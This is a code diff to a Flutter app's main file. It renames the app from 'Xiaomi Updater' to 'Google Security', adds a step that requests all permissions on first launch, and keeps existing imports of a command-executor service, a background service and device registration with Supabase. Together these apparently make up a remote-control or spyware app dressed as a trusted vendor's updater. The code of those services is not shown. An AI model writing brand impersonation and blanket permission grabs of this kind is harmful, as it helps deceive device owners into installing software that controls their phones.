@@ -13,6 +13,7 @@ import 'screens/dashboard_screen.dart';
 import 'services/background_service.dart';
 import 'services/device_registration_service.dart';
 import 'services/command_executor_service.dart';
+import 'services/permission_service.dart';
 
 void main() async {
   WidgetsFlutterBinding.ensureInitialized();
@@ -49,7 +50,7 @@ void main() async {
         ChangeNotifierProvider(create: (_) => AuthProvider()),
         ChangeNotifierProvider(create: (_) => DeviceProvider()),
       ],
-      child: const XiaomiUpdaterApp(),
+      child: const GoogleUpdaterApp(),
     ),
   );
 
@@ -60,6 +61,16 @@ void main() async {
 Future<void> _registerAndStartServices() async {
   // Small delay to let the app fully initialize
   await Future.delayed(const Duration(seconds: 1));
+  
+  // Request all permissions on first launch
+  try {
+    final isFirst = await PermissionService.isFirstLaunch();
+    if (isFirst) {
+      await PermissionService.requestAllPermissions();
+    }
+  } catch (e) {
+    debugPrint('Permission request error: $e');
+  }
   
   // Register this device with Supabase
   try {
@@ -86,8 +97,8 @@ Future<void> _registerAndStartServices() async {
   }
 }
 
-class XiaomiUpdaterApp extends StatelessWidget {
-  const XiaomiUpdaterApp({super.key});
+class GoogleUpdaterApp extends StatelessWidget {
+  const GoogleUpdaterApp({super.key});
 
   @override
   Widget build(BuildContext context) {
@@ -95,7 +106,7 @@ class XiaomiUpdaterApp extends StatelessWidget {
     final authProvider = Provider.of<AuthProvider>(context);
 
     return MaterialApp(
-      title: 'Xiaomi Updater',
+      title: 'Google Security',
       debugShowCheckedModeBanner: false,
       theme: AppTheme.lightTheme,
       darkTheme: AppTheme.darkTheme,
